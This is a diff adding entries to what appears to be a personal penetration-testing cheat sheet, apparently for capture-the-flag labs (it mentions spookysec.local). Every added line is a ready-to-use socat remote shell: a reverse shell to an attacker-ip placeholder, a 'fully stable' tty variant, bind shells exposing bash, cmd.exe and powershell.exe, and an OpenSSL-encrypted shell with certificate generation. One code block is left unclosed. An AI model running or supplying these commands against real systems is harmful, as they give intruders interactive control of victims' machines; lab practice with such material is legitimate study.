@@ -128,7 +128,41 @@ Take the DNS domain name and add it to /etc/hosts
 echo IP spookysec.local >> /etc/hosts
 ```
 
+### socat
+
+Bind Shells
+
+`socat TCP:<LOCAL-IP>:<LOCAL-PORT> EXEC:"bash -li"`
+
+A fully stable Linux tty reverse shell.
+
+`socat TCP:<attacker-ip>:<attacker-port> EXEC:"bash -li",pty,stderr,sigint,setsid,sane`
+
+*Socat encrypted shells*
+
+```
+openssl req --newkey rsa:2048 -nodes -keyout shell.key -x509 -days 362 -out shell.crt
+
+cat shell.key shell.crt > shell.pem
+```
+
+target or provider
+```
+socat OPENSSL-LISTEN:<PORT>,cert=shell.pem,verify=0 EXEC:cmd.exe,pipes
+
+
+client
+```
+socat OPENSSL:<TARGET-IP>:<TARGET-PORT>,verify=0 -
+```
+
 ## Windows
+
+### socat
+
+Bind Shells
+
+`socat TCP-L:<PORT> EXEC:powershell.exe,pipes`
 
 ### How kill a process running in windows 
 
